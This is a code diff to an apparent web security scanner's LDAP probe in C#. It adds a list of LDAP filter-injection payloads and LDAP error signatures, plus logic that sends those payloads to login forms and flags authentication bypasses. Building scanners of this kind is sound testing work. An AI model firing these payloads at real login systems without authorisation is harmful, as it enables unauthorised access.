@@ -48,17 +48,87 @@ public sealed class LdapScanProbe
         public bool HasFindings => Findings.Count > 0;
     }
 
-    private static readonly Dictionary<string, string> BaselinePayload = new(StringComparer.OrdinalIgnoreCase)
-    {
-        ["username"] = "clean_user",
-        ["password"] = "clean_pass"
-    };
+    /// <summary>Filter breakouts and wildcards, in the order they most often pay.</summary>
+    public static readonly string[] UserPayloads =
+    [
+        "*",
+        "*)(objectClass=*",
+        "*)(uid=*))(|(uid=*",
+        "admin*",
+        "*)(cn=*",
+        "admin)(&)"
+    ];
 
-    private static readonly Dictionary<string, string> AttackPayload = new(StringComparer.OrdinalIgnoreCase)
+    /// <summary>LDAP library and directory error text. A hit needs the text in the attack and not in the baseline.</summary>
+    public static readonly string[] ErrorSignatures =
+    [
+        "javax.naming.", "com.sun.jndi.ldap", "InvalidSearchFilterException", "LDAPException", "LdapException",
+        "Bad search filter", "ldap_search", "ldap_bind", "Protocol error occurred", "unbalanced parenthes",
+        "System.DirectoryServices", "DirectoryServicesCOMException", "Invalid DN syntax", "LDAP: error code"
+    ];
+
+    /// <summary>Login fields and body shape taken from a recorded login request.</summary>
+    public sealed record LoginShape(string UserField, string PassField, bool Form, Dictionary<string, string> Extra);
+
+    internal static LoginShape InferShape(string? requestBody, string? contentType)
     {
-        ["username"] = "*)(uid=*))(|(uid=*",
-        ["password"] = "x"
-    };
+        var fields = new Dictionary<string, string>(StringComparer.Ordinal);
+        var form = contentType?.Contains("x-www-form-urlencoded", StringComparison.OrdinalIgnoreCase) == true;
+        var body = requestBody?.Trim() ?? "";
+        if (body.StartsWith('{'))
+        {
+            try
+            {
+                using var doc = System.Text.Json.JsonDocument.Parse(body);
+                foreach (var p in doc.RootElement.EnumerateObject())
+                    if (p.Value.ValueKind == System.Text.Json.JsonValueKind.String)
+                        fields[p.Name] = p.Value.GetString() ?? "";
+            }
+            catch (System.Text.Json.JsonException) { }
+            form = false;
+        }
+        else if (body.Contains('='))
+        {
+            foreach (var pair in body.Split('&'))
+            {
+                var eq = pair.IndexOf('=');
+                if (eq > 0)
+                    fields[Uri.UnescapeDataString(pair[..eq].Replace('+', ' '))] = Uri.UnescapeDataString(pair[(eq + 1)..].Replace('+', ' '));
+            }
+            form = true;
+        }
+
+        var pass = fields.Keys.FirstOrDefault(k => k.Contains("pass", StringComparison.OrdinalIgnoreCase)
+                                                   || k.Equals("pwd", StringComparison.OrdinalIgnoreCase)) ?? "password";
+        var user = fields.Keys.FirstOrDefault(k => k != pass && System.Text.RegularExpressions.Regex.IsMatch(
+                       k, "user|login|email|uid|account|^name$|^cn$", System.Text.RegularExpressions.RegexOptions.IgnoreCase))
+                   ?? "username";
+        var extra = fields.Where(kv => kv.Key != user && kv.Key != pass)
+            .ToDictionary(kv => kv.Key, kv => kv.Value, StringComparer.Ordinal);
+        return new LoginShape(user, pass, form, extra);
+    }
+
+    internal static string? NewErrorSignature(string? baselineBody, string? attackBody)
+    {
+        if (string.IsNullOrEmpty(attackBody)) return null;
+        return ErrorSignatures.FirstOrDefault(sig =>
+            attackBody.Contains(sig, StringComparison.OrdinalIgnoreCase)
+            && (baselineBody == null || !baselineBody.Contains(sig, StringComparison.OrdinalIgnoreCase)));
+    }
+
+    private Task<LoginInjectionHelpers.LoginProbeResponse> PostAsync(string url, LoginShape shape, string user, string pass, LdapScanOptions options, CancellationToken ct)
+    {
+        var body = new Dictionary<string, string>(shape.Extra, StringComparer.Ordinal)
+        {
+            [shape.UserField] = user,
+            [shape.PassField] = pass
+        };
+        return shape.Form
+            ? LoginInjectionHelpers.PostFormAsync(_ctx, url, body, null, options.TimeoutMs,
+                followRedirects: false, options.IncludeBrowserCookies, ct)
+            : LoginInjectionHelpers.PostJsonAsync(_ctx, url, body, null, options.TimeoutMs,
+                followRedirects: false, options.IncludeBrowserCookies, ct);
+    }
 
     public async Task<LdapScanResult> RunAsync(LdapScanOptions options, CancellationToken ct = default)
     {
@@ -77,38 +147,55 @@ public sealed class LdapScanProbe
             ct.ThrowIfCancellationRequested();
             probed++;
 
-            var baseline = await LoginInjectionHelpers.PostJsonAsync(
-                _ctx, url, BaselinePayload, null, options.TimeoutMs,
-                followRedirects: false, options.IncludeBrowserCookies, ct);
+            var recorded = _ctx.Network.Entries.FirstOrDefault(e =>
+                e.Method.Equals("POST", StringComparison.OrdinalIgnoreCase)
+                && string.Equals(e.Url, url, StringComparison.OrdinalIgnoreCase)
+                && !string.IsNullOrEmpty(e.RequestBody));
+            var recordedType = recorded?.RequestHeaders
+                .FirstOrDefault(h => h.Key.Equals("Content-Type", StringComparison.OrdinalIgnoreCase)).Value;
+            var shape = recorded != null ? InferShape(recorded.RequestBody, recordedType) : InferShape(null, null);
 
-            if (baseline.Status is not (401 or 403))
-                continue;
+            var baseline = await PostAsync(url, shape, "clean_user_" + Guid.NewGuid().ToString("N")[..6], "clean_pass", options, ct);
+            var rejected = baseline.Status is 401 or 403;
+            var source = options.LoginUrls?.Contains(url) == true ? "explicit"
+                : recorded != null ? "network" : "scaffold";
 
-            var attack = await LoginInjectionHelpers.PostJsonAsync(
-                _ctx, url, AttackPayload, null, options.TimeoutMs,
-                followRedirects: false, options.IncludeBrowserCookies, ct);
-
-            if (!LoginInjectionHelpers.LdapBypassSuspected(attack, baseline))
-                continue;
-
-            var (hasSignal, detail) = LoginInjectionHelpers.ClassifyLdapAuthSignal(attack);
-            var severity = hasSignal
-                ? (attack.Status == 200 ? "critical" : "high")
-                : "medium";
-            var description = hasSignal
-                ? $"status flip 200 with auth signal ({detail})"
-                : "status flip from reject to 200 without auth signal";
-
-            findings.Add(new LdapFinding
+            foreach (var payload in UserPayloads)
             {
-                Severity = severity,
-                Url = url,
-                BaselineStatus = baseline.Status,
-                AttackStatus = attack.Status,
-                Detail = description,
-                Source = options.LoginUrls?.Contains(url) == true ? "explicit" : "scaffold"
-            });
-            _log($"  FLAG LDAP: {url} ({description})", "#F44747");
+                ct.ThrowIfCancellationRequested();
+                var attack = await PostAsync(url, shape, payload, "x", options, ct);
+
+                if (rejected && LoginInjectionHelpers.LdapBypassSuspected(attack, baseline))
+                {
+                    var (hasSignal, detail) = LoginInjectionHelpers.ClassifyLdapAuthSignal(attack);
+                    var severity = hasSignal ? (attack.Status == 200 ? "critical" : "high") : "medium";
+                    var description = hasSignal
+                        ? $"status flip 200 with auth signal ({detail}); payload '{payload}'"
+                        : $"status flip from reject to 200 without auth signal; payload '{payload}'";
+                    findings.Add(new LdapFinding
+                    {
+                        Severity = severity, Url = url,
+                        BaselineStatus = baseline.Status, AttackStatus = attack.Status,
+                        Detail = description, Source = source
+                    });
+                    _log($"  FLAG LDAP: {url} ({description})", "#F44747");
+                    break;
+                }
+
+                var sig = NewErrorSignature(baseline.Body, attack.Body);
+                if (sig != null)
+                {
+                    var description = $"LDAP error signature '{sig}' in response to payload '{payload}'";
+                    findings.Add(new LdapFinding
+                    {
+                        Severity = "medium", Url = url,
+                        BaselineStatus = baseline.Status, AttackStatus = attack.Status,
+                        Detail = description, Source = source
+                    });
+                    _log($"  FLAG LDAP: {url} ({description})", "#F44747");
+                    break;
+                }
+            }
         }
 
         return new LdapScanResult
